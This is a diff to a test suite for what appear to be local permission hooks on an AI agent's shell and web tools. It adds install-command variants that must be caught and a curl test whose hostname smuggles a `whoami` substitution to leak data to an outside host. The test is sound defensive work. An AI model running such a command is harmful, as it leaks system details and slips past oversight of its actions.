@@ -46,6 +46,11 @@ describe("Claude local checks", () => {
   });
   it.each([
     "npm i foo",
+    'bash -c "npm install foo"',
+    "/usr/local/bin/npm install foo",
+    "pnpm --filter @app/web add lodash",
+    "npm --prefix /app install",
+    "uv tool install ruff",
     "pnpm add foo",
     "pip3 install foo",
     "uv pip install foo",
@@ -59,6 +64,9 @@ describe("Claude local checks", () => {
     expect(await call("Bash", { command: "git status" })).toEqual({});
     expect(await call("WebFetch", {})).toMatchObject({
       hookSpecificOutput: { permissionDecision: "deny" },
+    });
+    expect(await call("Bash", { command: "curl https://a`whoami`.example.org/x" })).toMatchObject({
+      systemMessage: expect.stringContaining("dynamic"),
     });
     expect(await call("Bash", { command: "curl https://$HOST/path" })).toMatchObject({
       systemMessage: expect.stringContaining("dynamic"),
